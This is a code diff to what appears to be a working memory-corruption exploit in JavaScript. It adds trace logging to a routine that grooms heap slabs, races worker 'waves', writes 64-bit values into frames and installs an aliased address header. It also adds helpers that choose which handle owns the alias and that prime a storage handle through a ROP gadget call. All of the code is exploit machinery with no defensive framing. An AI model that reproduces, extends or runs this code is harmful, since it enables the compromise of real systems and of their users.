@@ -47,7 +47,6 @@ export function headerLeavesEntryDirty(paddedBytes, previousDirty) {
  */
 export async function installAddressHeader(input) {
     const config = input.config;
-    const markerOffset = input.markerOffset;
     const desiredBytes = input.desiredBytes;
     let stageName = input.stageName;
     const REQ = input.REQ;
@@ -113,6 +112,15 @@ export async function installAddressHeader(input) {
         return copyResult(false);
     }
 
+    const traceRetainedArray = message => {
+        if (isVerboseLogging() && stageName === "cache-retained-array") {
+            verboseLog(message).catch(() => {});
+        }
+    };
+
+    traceRetainedArray("PROMOTION TRACE: retained-array copy plan · steps=" + steps.length +
+        " bytes=" + padded.length + " dirty=" + addressCopyInputs.addressHeaderDirty);
+
     for (var stepIdx = 0; stepIdx < steps.length &&
         !stoppedByUser && !shouldStop?.(); stepIdx++) {
         var step = steps[stepIdx];
@@ -127,6 +135,10 @@ export async function installAddressHeader(input) {
             !stoppedByUser && !shouldStop?.(); attempt++) {
             addrAttempts++;
 
+            traceRetainedArray("PROMOTION TRACE: retained-array step " +
+                (stepIdx + 1) + "/" + steps.length + " attempt " + addrAttempts +
+                " dirty-write start");
+
             if (!writeDirtyData(savedHandle, dirtyFilePath, config.DIRTY_FILE_SIZE,
                                 dirtyWriteBuf, dirtyWritePkt)) {
                 return copyResult(false);
@@ -135,7 +147,7 @@ export async function installAddressHeader(input) {
             resetWaveState(waveData.frames, waveData.backups, REQ,
                            waveData.pktBackups, gates, waveExtra);
             var payloadSetup = configurePayload(step.bytes,
-                                                {config, markerOffset, REQ, fragmentBufs, triggerBuf});
+                                                {config, REQ, fragmentBufs, triggerBuf});
 
             if (!payloadSetup.configured) {
                 return copyResult(false);
@@ -147,6 +159,10 @@ export async function installAddressHeader(input) {
                 return copyResult(false);
             }
 
+            traceRetainedArray("PROMOTION TRACE: retained-array step " +
+                (stepIdx + 1) + "/" + steps.length + " attempt " + addrAttempts +
+                " group ready · launch start");
+
             prepareReleaseRequest(REQ[9], waveData.frames, sendIndices, group);
             write64(frameArgSlot(waveData.frames[12].frame,
                                  waveData.frames[12].count, sendIndices[12], 0),
@@ -156,6 +172,12 @@ export async function installAddressHeader(input) {
             var wave = executeWave(waveData.frames, rawScheduling,
                                    workerResources, gates, sendIndices,
                                    config.workerRoles);
+
+            traceRetainedArray("PROMOTION TRACE: retained-array step " +
+                (stepIdx + 1) + "/" + steps.length + " attempt " + addrAttempts +
+                " launch done · created=" + wave.created + " pinned=" + wave.pinned +
+                " started=" + wave.started + " joined=" + wave.joined);
+
             wavesStarted += wave.started === config.WORKER_COUNT
                 ? 1 : 0;
 
@@ -179,8 +201,7 @@ export async function installAddressHeader(input) {
 
             wavesJoined++;
 
-            var result = analyzeWave(stageName,
-                                     wave, waveData, group, false, analysis);
+            var result = analyzeWave(wave, waveData, group, false, analysis);
             var commitNumber = Number(result.commitResult) >>> 0;
             stepCommits.push(commitNumber);
 
@@ -194,6 +215,10 @@ export async function installAddressHeader(input) {
                                               sendIndices[9]) === 0;
             closeReservationGroup(group, !releaseWasSent, pktBuf);
             copyWavesTotal++;
+
+            traceRetainedArray("PROMOTION TRACE: retained-array step " +
+                (stepIdx + 1) + "/" + steps.length + " attempt " + addrAttempts +
+                " group closed");
 
             var accepted = result.window && result.preReleaseUsed !== null &&
                 result.preReleaseUsed >= config.FIELD_MINIMUM_CACHE_HELD &&
@@ -394,6 +419,68 @@ export function inspectStorageAliasCrossRead(input) {
     } catch (error) {
         return {state: "unavailable", error: null, readbackHex: null,
             detail: String(error?.message || error)};
+    }
+}
+
+/**
+ * Which primed handle owns the alias when the candidate's own readback stayed original.
+ *
+ * The aim lands at chunk 0 of the class-51 slab carved above the anchor, so the handle that
+ * opened that slab answers `aliased` at the alias offset: the pin when the class-51 stock ran
+ * out at the third open, the absorber when it ran out at the fourth, and the primary storage
+ * when the stock was exhausted by the first two opens. `absorberStates` takes one state or one
+ * state per absorber witness, so a rescue attempt with extra absorbers names the same target.
+ * `changed` is not a usable alias: its read came back as neither the prime nor the baseline
+ * bytes.
+ *
+ * @param {string|null} pinState The pin handle's cross-read state.
+ * @param {string|string[]|null|undefined} absorberStates The absorber witness state(s).
+ * @param {string|null} [storageState] The primary storage's cross-read state.
+ * @returns {string|null} `"pin"`, `"absorber"`, `"storage"` or null when no swap is warranted.
+ */
+export function pickAliasSwapTarget(pinState, absorberStates, storageState) {
+    if (pinState === "aliased") {
+        return "pin";
+    }
+
+    const states = Array.isArray(absorberStates) ? absorberStates : [absorberStates];
+
+    if (states.includes("aliased")) {
+        return "absorber";
+    }
+
+    if (storageState === "aliased") {
+        return "storage";
+    }
+
+    return null;
+}
+
+/**
+ * Read the first block through a storage so its descriptor for bucket 0 owns a real block.
+ * The alias header rewrites only a descriptor's key and range: a handle that was never read
+ * has no block behind that entry, so priming it is what turns a header landing in its array
+ * into a usable alias and makes a later read at ALIAS_OFFSET safe. Read-only.
+ */
+export function primeStorageOffsetZero(input) {
+    const storageHandle = input?.storageHandle;
+
+    if (!storageHandle) {
+        return {ok: false, error: null, hex: null, detail: "storage handle missing"};
+    }
+
+    try {
+        const buffer = allocPage(0x1000);
+        call_rop(GADGET_MEMSET, buffer, 0xA5n, 16n);
+        const read = ipcStorageRead(storageHandle, 0, 16, buffer);
+
+        if (!read || read.error !== 0) {
+            return {ok: false, error: read?.error ?? null, hex: null, detail: "prime read failed"};
+        }
+
+        return {ok: true, error: read.error, hex: readHexBytes(buffer, 16)};
+    } catch (error) {
+        return {ok: false, error: null, hex: null, detail: String(error?.message || error)};
     }
 }
 
